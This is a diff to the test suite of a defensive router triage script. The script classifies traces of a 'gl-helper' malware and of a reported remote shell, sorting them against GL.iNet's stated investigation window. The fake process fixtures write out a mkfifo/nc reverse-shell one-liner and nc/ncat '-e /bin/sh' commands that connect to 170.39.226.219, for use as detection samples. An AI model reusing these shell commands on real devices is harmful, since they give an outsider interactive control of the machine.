@@ -225,26 +225,43 @@ run "$D" "$OWL" --archive >/dev/null
 expect "firewall config is in the archive" 'tar -tzf "$(ls "$D"/out/*.tar.gz)" | grep -q "files/merged/etc/config/firewall"'
 umount "$D/m"
 
-echo; echo "=== 8. Pipe of the reported remote shell left in /tmp"
+echo; echo "=== 8. Pipe of the reported remote shell left in /tmp: GL.iNet's investigation or REVIEW, never IOC (2.63)"
+# GL.iNet's post of 4 December 2026: shells to 170.39.226.219 from 2026-11-20 19:13 to
+# 2026-11-21 12:57 UTC were its own investigation. The pipe's time is set with touch;
+# whether a running shell uses it is tested with the live processes below.
 D=$(mkscen pipe "$OWL")
 mnt "$D" "$OWL"
-mkdir -p "$D/m/tmp"; mkfifo "$D/m/tmp/f"
+mkdir -p "$D/m/tmp"; mkfifo "$D/m/tmp/f"; touch -d '2026-11-20 20:06:41 UTC' "$D/m/tmp/f"
 run "$D" "$OWL" --check >"$D/check.txt"; rc=$?
-grep -E -A1 '^ +IOC ' "$D/check.txt"
-expect "pipe /tmp/f = IOC, exit 1" '[ $rc = 1 ] && grep -q "IOC  *pipe  *\/tmp\/f" "$D/check.txt" && grep -q "last data 20.* UTC" "$D/check.txt"'
+grep -E -A1 '^ +(IOC|REVIEW|INFO) ' "$D/check.txt"
+expect "a pipe dated in GL.iNet's window = INFO glinet-investigation, exit 0, the clean verdict with the GL.iNet line" '[ $rc = 0 ] && grep -q "INFO  *glinet-investigation  *\/tmp\/f" "$D/check.txt" && grep -A1 "INFO  *glinet-investigation  *\/tmp\/f" "$D/check.txt" | grep -q "GL.iNet investigation, safe: pipe of GL.iNet.s own remote shell.*last data 2026-11-20 20:06:41 UTC" && ! grep -qE "^ +(IOC|REVIEW) " "$D/check.txt" && grep -q "Verdict: no gl-helper indicators found" "$D/check.txt" && grep -A1 "Verdict:" "$D/check.txt" | grep -q "Found: a remote shell GL.iNet says is its own investigation (INFO glinet-investigation)." && grep -q "INFO     glinet-investigation: GL.iNet.s own remote shell" "$D/check.txt"'
+expect "the legend under Result no longer names a remote shell for IOC" '! grep -q "IOC .*remote shell" "$D/check.txt"'
 run "$D" "$OWL" --fix >"$D/fix.txt"; rc=$?
-expect "fix removes the pipe, exit 2" '[ $rc = 2 ] && [ ! -e "$D/m/tmp/f" ] && grep -q "removed the pipe" "$D/fix.txt"'
+expect "--fix with only GL.iNet's pipe: nothing to fix, the pipe stays, exit 0" '[ $rc = 0 ] && [ -p "$D/m/tmp/f" ] && grep -q "No IOC found, nothing to remediate. REVIEW and INFO items were not touched." "$D/fix.txt" && ! grep -q "removed the pipe" "$D/fix.txt"'
+touch -d '2026-11-21 12:57:59 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check.txt"; rc=$?
+expect "the last second of the minute 12:57 still counts" '[ $rc = 0 ] && grep -q "INFO  *glinet-investigation  *\/tmp\/f" "$D/check.txt"'
+touch -d '2026-11-25 10:00:00 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check.txt"; rc=$?
+grep -E -A1 '^ +(IOC|REVIEW|INFO) ' "$D/check.txt"
+expect "a pipe dated 2026-11-25 with no shell running = REVIEW pipe with the reason, exit 0, clean verdict" '[ $rc = 0 ] && grep -A1 "REVIEW  *pipe  *\/tmp\/f" "$D/check.txt" | grep -q "pipe of a remote shell outside what GL.iNet confirmed: its last data was after GL.iNet.s window, and no shell of GL.iNet.s that still runs uses it. GL.iNet confirmed as its investigation only connections to 170.39.226.219 from 2026-11-20 19:13 to 2026-11-21 12:57 UTC, to port 5088, 30000-46005, 50000 or 50001" && ! grep -qE "^ +IOC " "$D/check.txt" && grep -q "Verdict: no gl-helper indicators found" "$D/check.txt" && ! grep -q "glinet-investigation" "$D/check.txt"'
+touch -d '2026-11-20 19:12:59 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check.txt"; rc=$?
+expect "one second before the window: REVIEW, before GL.iNet's window" '[ $rc = 0 ] && grep -A1 "REVIEW  *pipe  *\/tmp\/f" "$D/check.txt" | grep -q "its last data was before GL.iNet.s window"'
+touch -d '1970-01-01 00:05:00 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check.txt"; rc=$?
+expect "a pipe from a clock that was not set: REVIEW, and says so" '[ $rc = 0 ] && grep -A1 "REVIEW  *pipe  *\/tmp\/f" "$D/check.txt" | grep -q "its time is from before the clock was set.*clock was not set, not a real date"'
 umount "$D/m"
 
-echo; echo "=== 8a. Only the shell's pipe: the owner's rc.local and crontab stay (issue 5)"
+echo; echo "=== 8a. Only a pipe outside GL.iNet's window: --fix changes nothing, rc.local and the crontab stay (issue 5, 2.63)"
 D=$(mkscen pipeown "$OWL")
 mnt "$D" "$OWL"
 mkdir -p "$D/m/tmp" "$D/m/etc/crontabs"; mkfifo "$D/m/tmp/f"
 printf '/usr/bin/my-own-thing &\nexit 0\n' >"$D/m/etc/rc.local"
 echo '0 3 * * * /usr/bin/my-backup' >"$D/m/etc/crontabs/root"
 run "$D" "$OWL" --fix >"$D/fix.txt"; rc=$?
-grep -E 'left /|removed|restored' "$D/fix.txt"
-expect "fix removes the pipe and leaves rc.local and the crontab, exit 2" '[ $rc = 2 ] && [ ! -e "$D/m/tmp/f" ] && grep -q my-own-thing "$D/m/etc/rc.local" && grep -q my-backup "$D/m/etc/crontabs/root" && grep -q "left /etc/rc.local as it is" "$D/fix.txt"'
+grep -E 'left /|removed|restored|nothing to' "$D/fix.txt"
+expect "fix leaves the pipe of today, rc.local and the crontab, exit 0" '[ $rc = 0 ] && [ -p "$D/m/tmp/f" ] && grep -q my-own-thing "$D/m/etc/rc.local" && grep -q my-backup "$D/m/etc/crontabs/root" && grep -q "nothing to remediate" "$D/fix.txt" && grep -q "REVIEW  *pipe  *\/tmp\/f" "$D/fix.txt"'
 umount "$D/m"
 
 echo; echo "=== 8b. Blocking the older backdoor's servers is not the backdoor (issue 5)"
@@ -304,7 +321,7 @@ expect "ZeroTier identity listed once, from the configuration" '[ $(C | grep -c 
 expect "Tailscale state of the router" 'C | grep -q "Tailscale  */etc/tailscale/tailscaled.state"'
 expect "no key content or public key anywhere in the output" '! grep -q "SECRET\|AAAATESTPUB" "$D/check.txt"'
 expect "no advice to revoke without indicators" '! grep -q "listed above under" "$D/check.txt" && ! grep -q "treat all of these as copied" "$D/check.txt"'
-mkdir -p "$D/m/tmp"; mkfifo "$D/m/tmp/f"
+mkdir -p "$D/m/etc/config/.gl"; echo x >"$D/m/etc/config/.gl/gl-helper"
 run "$D" "$OWC" --check >"$D/check2.txt"; rc=$?
 expect "with an indicator: exit 1, the advice to revoke and a pointer to the list" '[ $rc = 1 ] && grep -q "treat all of these as copied" "$D/check2.txt" && grep -q "listed above under" "$D/check2.txt"'
 umount "$D/m"
@@ -960,7 +977,7 @@ mnt "$D" "$OWL"
 run "$D" "$OWL" --check >"$D/check.txt"
 grep -B1 'csa.gl-i.net/#' "$D/check.txt"
 expect "the address is short: the host, a # and nine characters without I, L, O or U" 'grep -qE "^   >>> https://csa\.gl-i\.net/#[0-9A-HJKMNP-TV-Z]{9}$" "$D/check.txt"'
-mkdir -p "$D/m/tmp" "$D/m/etc/config"; mkfifo "$D/m/tmp/f"; printf '#!/bin/sh\nmy-own-thing\n' >"$D/m/etc/rc.local"
+mkdir -p "$D/m/etc/config/.gl"; echo x >"$D/m/etc/config/.gl/gl-helper"; printf '#!/bin/sh\nmy-own-thing\n' >"$D/m/etc/rc.local"
 printf "config cloud\n\toption enable '1'\n" >"$D/m/etc/config/gl-cloud"; printf 'x http://up.adguardns.org/\n' >"$D/m/etc/config/other"
 run "$D" "$OWL" --check >"$D/check2.txt"
 GL_TRIAGE_RESULT_URL=http://127.0.0.1/x/ run "$D" "$OWL" --fix >"$D/fix.txt"
@@ -968,8 +985,8 @@ if command -v node >/dev/null 2>&1; then
 	V=$(sed -n 's/^VERSION=//p' "$T")
 	expect "clean: this version, a router, no findings, GoodCloud not known" '[ "$(readcode "$D/check.txt" 1 csa.gl-i.net)" = "v=$V p=r k= g=x n=0 f=0 rv=0" ]'
 	readcode "$D/check2.txt" 1 csa.gl-i.net
-	expect "pipe, changed rc.local and a backdoor server: their kinds, GoodCloud on" '[ "$(readcode "$D/check2.txt" 1 csa.gl-i.net)" = "v=$V p=r k=pp.bh.pe g=1 n=0 f=0 rv=0" ]'
-	expect "after --fix the address still names what was found, and says the fix is incomplete" '[ "$(readcode "$D/fix.txt" 1 127.0.0.1/x)" = "v=$V p=r k=pp.bh.pe g=1 n=0 f=3 rv=0" ]'
+	expect "a malware file, changed rc.local and a backdoor server: their kinds, GoodCloud on" '[ "$(readcode "$D/check2.txt" 1 csa.gl-i.net)" = "v=$V p=r k=mk.bh.pe g=1 n=0 f=0 rv=0" ]'
+	expect "after --fix the address still names what was found, and says the fix is incomplete" '[ "$(readcode "$D/fix.txt" 1 127.0.0.1/x)" = "v=$V p=r k=mk.bh.pe g=1 n=0 f=3 rv=0" ]'
 else
 	echo "  SKIP: reading the codes back needs node"
 fi
@@ -993,6 +1010,18 @@ if command -v node >/dev/null 2>&1; then
 fi
 expect "an unknown model or a version that does not fit: the short address, as before" 'grep -qE "csa\.gl-i\.net/#[0-9A-HJKMNP-TV-Z]{9}$" "$D/check5.txt" && grep -qE "csa\.gl-i\.net/#[0-9A-HJKMNP-TV-Z]{9}$" "$D/check6.txt" && ! grep -q "the model and its firmware version" "$D/check5.txt"'
 expect "nothing of a path or a name is in the address" '! grep "csa.gl-i.net/#" "$D/check2.txt" | grep -qi "rc.local\|adguard\|tmp"'
+umount "$D/m"
+# The remote shell is in no result code since 2.63: GL.iNet's investigation counts for
+# nothing, a trace outside it only as a change listed for review
+D=$(mkscen linkpipe "$OWL")
+mnt "$D" "$OWL"
+mkdir -p "$D/m/tmp"; mkfifo "$D/m/tmp/f"; touch -d '2026-11-20 20:06:41 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check.txt"
+touch -d '2026-11-25 10:00:00 UTC' "$D/m/tmp/f"
+run "$D" "$OWL" --check >"$D/check2.txt"
+if command -v node >/dev/null 2>&1; then
+	expect "the pipe gives no kind in the code: GL.iNet's is like a clean device, one outside its window a change for review" '[ "$(readcode "$D/check.txt" 1 csa.gl-i.net)" = "v=$V p=r k= g=x n=0 f=0 rv=0" ] && [ "$(readcode "$D/check2.txt" 1 csa.gl-i.net)" = "v=$V p=r k= g=x n=0 f=0 rv=-1" ]'
+fi
 umount "$D/m"
 
 echo "=== a copy of this script on the device is not a trace"
@@ -1555,7 +1584,8 @@ if [ -n "$BB" ] && file -L "$BB" | grep -q 'statically linked'; then
 	live --no-report >"$L/procs.txt"
 	expect "a process that only names a server, the address or a path is REVIEW" 'grep -A1 "REVIEW  *process  *5001" "$L/procs.txt" | grep -q "names a server of the malware, but does not fetch" && grep -A1 "REVIEW  *process  *5002" "$L/procs.txt" | grep -q "not made like it" && grep -A1 "REVIEW  *process  *5003" "$L/procs.txt" | grep -q "names a path of the malware, but does not run it" && ! grep -qE "IOC  *process  *500[123]" "$L/procs.txt"'
 	expect "a process that blocks a server is INFO" 'grep -q "INFO  *process  *5004" "$L/procs.txt" && ! grep -qE "(IOC|REVIEW)  *process  *5004" "$L/procs.txt"'
-	expect "a fetch, nc, cat of the pipe, the malware's script and the reported shell line are IOC" 'grep -A1 "IOC  *process  *5005" "$L/procs.txt" | grep -q "fetches from a server" && grep -A1 "IOC  *process  *5006" "$L/procs.txt" | grep -q "remote shell reported" && grep -q "IOC  *process  *5007" "$L/procs.txt" && grep -q "IOC  *process  *5008" "$L/procs.txt" && grep -A1 "IOC  *process  *5009" "$L/procs.txt" | grep -q "remote shell reported"'
+	expect "a fetch and the malware's script are IOC" 'grep -A1 "IOC  *process  *5005" "$L/procs.txt" | grep -q "fetches from a server" && grep -q "IOC  *process  *5008" "$L/procs.txt"'
+	expect "nc, cat of the pipe and the reported shell line are the remote shell: REVIEW, no start to read and port 4444 (2.63)" '(for n in 5006 5007 5009; do grep -A1 "REVIEW  *process  *$n" "$L/procs.txt" | grep -q "remote shell outside what GL.iNet confirmed: its start cannot be read; it uses port 4444. GL.iNet confirmed" || exit 1; done) && ! grep -qE "IOC  *process  *500[679]" "$L/procs.txt"'
 	rm -r "$L"/proc/500?
 	# variants of the shell, a script started with ".", and a name that tries to hide a process
 	fp 5011 ncat 'ncat\000170.39.226.219\0004444\0-e\0/bin/sh\0'
@@ -1564,8 +1594,73 @@ if [ -n "$BB" ] && file -L "$BB" | grep -q 'statically linked'; then
 	fp 5014 nc 'nc\000170.39.226.219\0004444\0-e\0/bin/sh\0--\0gl-helper-triage\0'
 	fp 5015 sh 'sh\0/root/gl-helper-triage.sh\0--check\0'
 	live --no-report >"$L/procs2.txt"
-	expect "ncat, telnet, a sourced script of the malware and a hiding name are IOC; this script itself is not" '(for n in 5011 5012 5013 5014; do grep -q "IOC  *process  *$n" "$L/procs2.txt" || exit 1; done) && ! grep -q "process  *5015" "$L/procs2.txt"'
+	expect "ncat, telnet and a hiding name are the remote shell (REVIEW), a sourced script of the malware is IOC; this script itself is not listed" '(for n in 5011 5012 5014; do grep -A1 "REVIEW  *process  *$n" "$L/procs2.txt" | grep -q "remote shell outside what GL.iNet confirmed" || exit 1; done) && grep -q "IOC  *process  *5013" "$L/procs2.txt" && ! grep -qE "IOC  *process  *501[124]" "$L/procs2.txt" && ! grep -q "process  *5015" "$L/procs2.txt"'
 	rm -r "$L"/proc/501?
+	# GL.iNet's investigation (its post of 4 December 2026; since 2.63): a remote shell to
+	# 170.39.226.219 that started from 2026-11-20 19:13 to 2026-11-21 12:57 UTC, on port
+	# 5088, 30000-46005, 50000 or 50001, is INFO glinet-investigation, every other shell trace
+	# to 170.39.226.0/24 is REVIEW. A process's start comes from the boot time in /proc/stat
+	# and its start tick (100 a second), a connection from /proc/net/tcp and the socket a
+	# process holds open. The second stage of the test above is set aside meanwhile.
+	mv "$L/proc/4242" "$L/proc-4242"
+	BT=$(date -u -d '2026-11-20 12:00:00 UTC' +%s)
+	echo "btime $BT" >"$L/proc/stat"
+	gp() { # pid comm cmdline start
+		fp "$1" "$2" "$3"; mkdir -p "$L/proc/$1/fd"
+		echo "$1 ($2) S 1 1 1 0 -1 0 0 0 0 0 0 0 0 0 20 0 1 0 $((($(date -u -d "$4" +%s) - BT) * 100)) 0 0" >"$L/proc/$1/stat"
+	}
+	gshell() { # start, host, port: the reported loop, as the processes 5101 to 5103
+		rm -rf "$L"/proc/510?
+		gp 5101 sh "sh\0-c\0rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $2 $3 >/tmp/f\0" "$1"
+		gp 5102 nc "nc\000$2\000$3\0" "$1"
+		gp 5103 cat 'cat\0/tmp/f\0' "$1"
+		ln -s 'socket:[777]' "$L/proc/5102/fd/3"
+	}
+	# 192.168.8.1 to 170.39.226.219:5088, established: one held by nc of the shell, one by curl
+	mkdir -p "$L/proc/net"
+	{ echo '  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode'
+	  echo '   0: 0108A8C0:9C40 DBE227AA:13E0 01 00000000:00000000 00:00000000 00000000     0        0 777 1 0000000000000000 20 4 0 10 -1'
+	  echo '   1: 0108A8C0:9C41 DBE227AA:13E0 01 00000000:00000000 00:00000000 00000000     0        0 778 1 0000000000000000 20 4 0 10 -1'; } >"$L/proc/net/tcp"
+	gshell '2026-11-20 20:06:40 UTC' 170.39.226.219 5088
+	gp 5104 curl 'curl\0-s\0http://192.168.8.1/\0' '2026-11-20 20:10:00 UTC'; ln -s 'socket:[778]' "$L/proc/5104/fd/3"
+	mkfifo "$L/tmp/f"
+	live --no-report >"$L/gli.txt"; rc=$?
+	grep -E -A1 '^ +(IOC|REVIEW|INFO) ' "$L/gli.txt" | cut -c1-200
+	expect "a shell whose earliest start lies in GL.iNet's window: each process INFO glinet-investigation, with its start and that a restart ends it" '(for n in 5101 5102 5103; do grep -A1 "INFO  *glinet-investigation  *$n" "$L/gli.txt" | grep -q "GL.iNet investigation, safe: GL.iNet.s own remote shell from its investigation (its post of 4 December 2026). It still runs and keeps trying to reach 170.39.226.219; a restart ends it. started 2026-11-20 20:06:40 UTC comm=" || exit 1; done)'
+	expect "GL.iNet's shell alone: no IOC, exit 0, the clean verdict and under it the GL.iNet line" '[ $rc = 0 ] && ! grep -qE "^ +IOC " "$L/gli.txt" && ! grep -qE "(REVIEW|IOC)  *process  *510[123]" "$L/gli.txt" && grep -A1 "Verdict: no gl-helper indicators found" "$L/gli.txt" | grep -q "Found: a remote shell GL.iNet says is its own investigation (INFO glinet-investigation)."'
+	expect "the pipe of today is INFO while a shell of GL.iNet's uses it" 'grep -A1 "INFO  *glinet-investigation  */tmp/f" "$L/gli.txt" | grep -q "pipe of GL.iNet.s own remote shell from its investigation (its post of 4 December 2026), which still runs and uses it; last data 20"'
+	expect "a connection held by GL.iNet's shell is INFO, one held by another process REVIEW" 'grep -A1 "INFO  *glinet-investigation  *170.39.226.0/24" "$L/gli.txt" | grep -q "connection of GL.iNet.s own remote shell .*170.39.226.219:5088  5102/nc" && grep -A1 "REVIEW  *connection  *170.39.226.0/24" "$L/gli.txt" | grep -q "connection outside what GL.iNet confirmed: it is held by a process that is not GL.iNet.s shell. GL.iNet confirmed .*: 192.168.8.1:40001 -> 170.39.226.219:5088  5104/curl" && ! grep -q "IOC  *connection" "$L/gli.txt"'
+	live --show-report >"$L/gli-report.txt"
+	expect "the report keeps the start, the port and the pipe's time of GL.iNet's shell, and lists no shell" 'grep -q "\"shell_started\": \"2026-11-20 20:06:40 UTC\",$" "$L/gli-report.txt" && grep -q "\"shell_ports\": \[5088\],$" "$L/gli-report.txt" && grep -q "\"pipe_time\": \"20[0-9-]* [0-9:]* UTC\",$" "$L/gli-report.txt" && grep -q "\"findings\": \[\],$" "$L/gli-report.txt" && grep -q "\"ioc\": 0,$" "$L/gli-report.txt" && ! sed -n "/^== Anonymous report/,\$p" "$L/gli-report.txt" | grep -qi "glinet\|remote-shell\|\"process"'
+	live --color >"$L/gli-ask.txt"
+	expect "the Network section shows GL.iNet's connection dim and the other one in REVIEW's color, none in red" 'grep "5102/nc" "$L/gli-ask.txt" | grep -q "^   $(printf "\033")\[2m192.168.8.1:40000" && grep "5104/curl" "$L/gli-ask.txt" | grep -q "^   $(printf "\033")\[36m192.168.8.1:40001" && ! grep "170.39.226.219:5088 " "$L/gli-ask.txt" | grep -q "$(printf "\033")\[1;31m"'
+	expect "the offer of the report: nothing known was found, and it carries the shell's times" 'grep -q "Nothing known was found" "$L/gli-ask.txt" && grep -q "Also, for the remote shell found here: when it started, its port and its pipe.s time." "$L/gli-ask.txt"'
+	# --fix with GL.iNet's shell alone: one of its processes is a real one of this test, so a
+	# kill would show
+	rm -r "$L/proc/5104"; sed -i '/ 778 /d' "$L/proc/net/tcp"
+	sleep 300 & SP=$!
+	gp "$SP" nc 'nc\000170.39.226.219\00036123\0' '2026-11-21 03:00:00 UTC'
+	live --no-report --fix >"$L/gli-fix.txt"; rc=$?
+	grep -E 'nothing to|killed|removed' "$L/gli-fix.txt"
+	expect "--fix with only GL.iNet's shell: nothing to fix, no process ended, the pipe stays, exit 0" '[ $rc = 0 ] && grep -q "No IOC found, nothing to remediate. REVIEW and INFO items were not touched." "$L/gli-fix.txt" && kill -0 "$SP" 2>/dev/null && [ -p "$L/tmp/f" ] && grep -q "INFO  *glinet-investigation  *$SP" "$L/gli-fix.txt" && ! grep -q "killed\|removed the pipe" "$L/gli-fix.txt"'
+	kill "$SP" 2>/dev/null; wait "$SP" 2>/dev/null; rm -r "${L:?}/proc/$SP"; rm -f "$L"/tmp/gl-triage-*
+	# a process of the loop that started again later: the shell is judged by its earliest start
+	gshell '2026-11-20 20:06:40 UTC' 170.39.226.219 5088
+	rm -r "$L/proc/5102"; gp 5102 nc 'nc\000170.39.226.219\0005088\0' '2026-12-01 08:00:00 UTC'
+	live --no-report >"$L/gli2.txt"; rc=$?
+	expect "an nc of the loop that started on 2026-12-01 is GL.iNet's too: the shell started in the window" '[ $rc = 0 ] && grep -A1 "INFO  *glinet-investigation  *5102" "$L/gli2.txt" | grep -q "started 2026-12-01 08:00:00 UTC (the shell: 2026-11-20 20:06:40 UTC) comm=nc"'
+	# outside GL.iNet's window, its ports or its address: REVIEW with the reason, never IOC
+	for c in '2026-11-20 18:00:00 UTC|170.39.226.219|5088|it started before GL.iNet.s window' \
+		'2026-11-25 10:00:00 UTC|170.39.226.219|5088|it started after GL.iNet.s window' \
+		'2026-11-20 20:06:40 UTC|170.39.226.219|4444|it uses port 4444' \
+		'2026-11-20 20:06:40 UTC|170.39.226.7|5088|it names 170.39.226.7'; do
+		IFS='|' read -r st h pt why <<<"$c"
+		gshell "$st" "$h" "$pt"
+		live --no-report >"$L/glir.txt"; rc=$?
+		expect "a shell started $st to $h port $pt: REVIEW ($why), exit 0, clean verdict" '[ $rc = 0 ] && (for n in 5101 5102 5103; do grep -A1 "REVIEW  *process  *$n" "$L/glir.txt" | grep -q "remote shell outside what GL.iNet confirmed: $why. GL.iNet confirmed as its investigation only connections to 170.39.226.219 from 2026-11-20 19:13 to 2026-11-21 12:57 UTC, to port 5088, 30000-46005, 50000 or 50001 (its post of 4 December 2026)." || exit 1; done) && ! grep -q "glinet-investigation" "$L/glir.txt" && ! grep -qE "^ +IOC " "$L/glir.txt" && grep -q "Verdict: no gl-helper indicators found" "$L/glir.txt"'
+	done
+	expect "with a shell outside what GL.iNet confirmed, the pipe of today and the shell's connection are REVIEW too" 'grep -A1 "REVIEW  *pipe  */tmp/f" "$L/glir.txt" | grep -q "no shell of GL.iNet.s that still runs uses it" && grep -A1 "REVIEW  *connection  *170.39.226.0/24" "$L/glir.txt" | grep -q "the shell that holds it is outside it as well"'
+	rm -r "$L"/proc/510? "$L/proc/stat" "$L/proc/net"; rm "$L/tmp/f"; mv "$L/proc-4242" "$L/proc/4242"
 	# a respawn loop, more tools, a program from /tmp, a probe, a block taken away, and this
 	# script's name on a program that is not this script (review of 2.53)
 	mkdir -p "$L/tmp/self"; cp "$T" "$L/tmp/self/gl-helper-triage.sh"; echo payload >"$L/tmp/gl-helper-triage.sh"; echo payload >"$L/tmp/gb"
@@ -1641,8 +1736,11 @@ if [ -n "$BB" ] && file -L "$BB" | grep -q 'statically linked'; then
 	printf '#!/bin/sh\necho "*nat"\necho "-A SDWAN_IP_MAPPING -d 127.0.0.1/32 -j DNAT --to-destination 127.0.0.1"\necho COMMIT\n' >"$L/rom/usr/sbin/iptables-save"
 	chmod +x "$L/rom/usr/sbin/iptables-save"; cp -p "$L/rom/usr/sbin/iptables-save" "$L/usr/sbin/iptables-save"
 	livep() { PATH=/usr/sbin:/bin TMPDIR=/tmp GL_TRIAGE_REPORT_URL=http://127.0.0.1:9/ chroot "$L" /bin/sh /t.sh --no-device-id "$@" </dev/null 2>&1; }
-	livep --no-report >"$L/tool.txt"
+	mv "$L/proc/4242" "$L/proc-4242"
+	livep --no-report >"$L/tool.txt"; rc=$?
+	mv "$L/proc-4242" "$L/proc/4242"
 	expect "a tool that is the base image's is run: its rule is found" 'grep -q "Trusted tools  *yes (/rom/bin/busybox" "$L/tool.txt" && grep -q "IOC  *fw-rule" "$L/tool.txt" && ! grep -q "tool-skipped" "$L/tool.txt"'
+	expect "the firewall rule is still IOC and makes the verdict ATTACKED, exit 1; its text no longer blames the shell (2.63)" '[ $rc = 1 ] && grep -q "Verdict: ATTACKED - a command sent through GoodCloud ran on this device" "$L/tool.txt" && grep -A1 "IOC  *fw-rule" "$L/tool.txt" | grep -q "rule left by a crafted command from the cloud; the command that opened the reported remote shell began with it" && grep -q "GL.iNet says was its own investigation where it matches the times and ports it gave." "$L/tool.txt" && ! grep -q "No malware files and no remote shell" "$L/tool.txt"'
 	echo 'echo changed >/dev/null' >>"$L/usr/sbin/iptables-save"
 	livep --no-report >"$L/tool.txt"
 	grep -E -A1 'tool-skipped' "$L/tool.txt"
@@ -1984,15 +2082,15 @@ EOF
 	ktable tmp/.dg known_safe
 	lk --lookup >"$K/safe.txt"; rc=$?
 	expect "known_safe: verdict, exit code, REVIEW count and result code stay; the list knowing it is said" '[ $rc = 0 ] && grep -q "Verdict: no gl-helper indicators found" "$K/safe.txt" && [ "$(grep -o "Summary: .*" "$K/safe.txt")" = "$(grep -o "Summary: .*" "$K/nolookup.txt")" ] && [ "$(codebits "$K/safe.txt")" = "$(codebits "$K/nolookup.txt")" ] && [ "$(under "$K/safe.txt" "   REVIEW   tmp-file        /tmp/.dg")" = "community list: probably safe, not a proof" ] && [ "$(under "$K/safe.txt" "   REVIEW   tmp-file        /tmp/.lp")" = "community list: not known" ] && grep -q "^   1 probably safe, 1 not known. Each answer stands under its finding below.$" "$K/safe.txt" && grep -q "The community list has 1 of them as probably safe" "$K/safe.txt" && grep -q "probably safe: marked so by the maintainers, or part of a known release. Not a proof:" "$K/safe.txt" && ! grep -q "lookup-bad" "$K/safe.txt"'
-	# a trace the script found itself: the remote shell's pipe
-	mkfifo "$KL/tmp/f"
+	# a trace the script found itself: a file of the malware
+	mkdir -p "$KL/etc/config/.gl"; echo x >"$KL/etc/config/.gl/gl-helper"
 	ktable tmp/.dg known_safe tmp/.lp known_safe
 	lk --lookup >"$K/ioc.txt"; rc=$?
 	expect "a trace found on the device stays: known_safe for every file, still INFECTED, exit 1" '[ $rc = 1 ] && grep -q "Summary: IOC=1 " "$K/ioc.txt" && grep -q "Verdict: INFECTED - gl-helper indicators found" "$K/ioc.txt"'
 	ktable tmp/.dg known_bad
 	lk --lookup >"$K/ioc2.txt"; rc=$?
 	expect "with a trace of its own, the verdict stays and known_bad adds a line to it" '[ $rc = 1 ] && grep -q "Summary: IOC=2 " "$K/ioc2.txt" && grep -q "Verdict: INFECTED - gl-helper indicators found" "$K/ioc2.txt" && grep -q "Also: a file listed for review is known malware (community list)." "$K/ioc2.txt" && ! grep -q "Verdict: INFECTED - a file listed" "$K/ioc2.txt"'
-	rm "$KL/tmp/f"
+	rm -r "$KL/etc/config"
 	# the attack reached the device (an empty mp_ip_mapping_info, AstroWarp off) and a file is
 	# known malware: the verdict must not say that no malware files were found (review of 2.60)
 	: >"$KL/etc/mp_ip_mapping_info"
